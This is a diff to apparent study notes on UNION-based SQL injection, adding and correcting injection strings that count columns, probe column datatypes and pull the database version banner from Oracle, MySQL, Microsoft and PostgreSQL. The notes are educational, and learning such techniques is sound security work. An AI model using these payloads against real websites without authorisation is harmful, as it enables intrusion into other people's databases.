@@ -5,7 +5,7 @@ This includes:-
 
 Database Type         Query
 1)Microsoft,MySql     select @@version
-2)Oracle              select * FROM v$version
+2)Oracle              select banner FROM v$version
 3)PostgreSQL          select version()
 
 (Pnemonic - M,N,O,P)
@@ -18,6 +18,7 @@ For example, you could use a UNION attack with the following input:
 HOW TO DETECT:
 (1) determine the number of columns-
 QUERY-> ' ORDER BY 1 -- (this query will determine the number of columns present in the table)
+(ANOTHER METHOD TO DETECT THE NUMBER OF COLUMNS:- UNION SELECT NULL,NULL...)
 
 (2) determine the datatype:
 QUERY-> ' UNION SELECT 'a', NULL --
@@ -31,9 +32,8 @@ QUERY-> ' UNION select 'a', 'a' from DUAL --
 
 
 (3) TO RETRIEVE THE DATABASE TYPE AND VERION:
-QUERY-> ' UNION SELECT banner, NULL FROM v$version
-
-
+QUERY-> ' UNION SELECT banner, NULL FROM v$version --
+(here banner will retrieve the version information)
 
 
 <--MYSQL/MICROSOFT-->
